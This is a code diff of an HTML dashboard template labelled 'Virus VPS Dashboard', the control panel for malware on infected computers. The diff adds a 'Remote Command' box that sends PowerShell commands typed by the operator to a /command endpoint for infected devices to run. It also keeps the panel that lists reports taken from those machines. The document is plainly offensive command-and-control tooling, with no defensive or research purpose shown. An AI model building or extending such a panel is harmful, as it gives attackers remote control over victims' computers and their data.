@@ -54,13 +54,62 @@
             font-weight: bold;
             color: #e94560;
         }
+        .command-box {
+            background: #1a1a2e;
+            padding: 20px;
+            border-radius: 10px;
+            border: 1px solid #16213e;
+            margin-bottom: 20px;
+        }
+        .command-box h3 {
+            color: #e94560;
+            margin-bottom: 10px;
+            font-size: 16px;
+        }
+        .command-box .input-row {
+            display: flex;
+            gap: 10px;
+        }
+        .command-box input {
+            flex: 1;
+            padding: 12px 15px;
+            border-radius: 5px;
+            border: 1px solid #16213e;
+            background: #0a0a0a;
+            color: #e0e0e0;
+            font-size: 14px;
+            font-family: 'Courier New', monospace;
+        }
+        .command-box button {
+            background: #e94560;
+            color: white;
+            border: none;
+            padding: 12px 25px;
+            border-radius: 5px;
+            cursor: pointer;
+            font-size: 14px;
+            font-weight: bold;
+        }
+        .command-box button:hover {
+            background: #c73650;
+        }
+        .command-box .status {
+            margin-top: 10px;
+            font-size: 13px;
+            color: #888;
+        }
         .reports {
             background: #1a1a2e;
             padding: 20px;
             border-radius: 10px;
             border: 1px solid #16213e;
-            max-height: 60vh;
+            max-height: 50vh;
             overflow-y: auto;
+        }
+        .reports h3 {
+            color: #e94560;
+            margin-bottom: 15px;
+            font-size: 16px;
         }
         .report-item {
             background: #16213e;
@@ -80,7 +129,7 @@
             white-space: pre-wrap;
             word-break: break-all;
         }
-        .btn {
+        .btn-clear {
             background: #e94560;
             color: white;
             border: none;
@@ -90,7 +139,7 @@
             font-size: 14px;
             margin-top: 15px;
         }
-        .btn:hover {
+        .btn-clear:hover {
             background: #c73650;
         }
         .empty {
@@ -116,7 +165,7 @@
 <body>
     <div class="header">
         <h1><span class="live-dot"></span>Virus VPS Dashboard</h1>
-        <p>Real-time reports from infected machines</p>
+        <p>Real-time reports & remote command execution</p>
     </div>
 
     <div class="stats">
@@ -125,16 +174,22 @@
             <p>{{ reports|length }}</p>
         </div>
         <div class="stat-card">
-            <h3>Infected Machines</h3>
-            <p>{{ reports|length }}</p>
-        </div>
-        <div class="stat-card">
             <h3>Last Report</h3>
             <p style="font-size:16px">{{ reports[-1].timestamp[:16] if reports else 'None' }}</p>
         </div>
     </div>
 
+    <div class="command-box">
+        <h3>🖥️ Remote Command</h3>
+        <div class="input-row">
+            <input type="text" id="commandInput" placeholder="Enter PowerShell command... e.g. Get-Process, dir C:\, whoami" />
+            <button onclick="sendCommand()">Execute</button>
+        </div>
+        <div class="status" id="cmdStatus"></div>
+    </div>
+
     <div class="reports">
+        <h3>📡 Reports</h3>
         {% if reports %}
             {% for report in reports|reverse %}
             <div class="report-item">
@@ -149,15 +204,38 @@
         {% endif %}
     </div>
 
-    <button class="btn" onclick="clearReports()">Clear All Reports</button>
+    <button class="btn-clear" onclick="clearReports()">Clear All Reports</button>
 
     <script>
+        function sendCommand() {
+            const cmd = document.getElementById('commandInput').value.trim();
+            if (!cmd) {
+                document.getElementById('cmdStatus').textContent = 'Please enter a command';
+                return;
+            }
+            fetch('/command', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ command: cmd })
+            })
+            .then(r => r.json())
+            .then(data => {
+                document.getElementById('cmdStatus').textContent = '✅ Command sent! Waiting for device to execute...';
+            })
+            .catch(err => {
+                document.getElementById('cmdStatus').textContent = '❌ Error: ' + err;
+            });
+        }
+
         function clearReports() {
             fetch('/clear', { method: 'POST' })
                 .then(() => location.reload());
         }
 
-        // Auto-refresh every 5 seconds
+        document.getElementById('commandInput').addEventListener('keypress', function(e) {
+            if (e.key === 'Enter') sendCommand();
+        });
+
         setInterval(() => location.reload(), 5000);
     </script>
 </body>
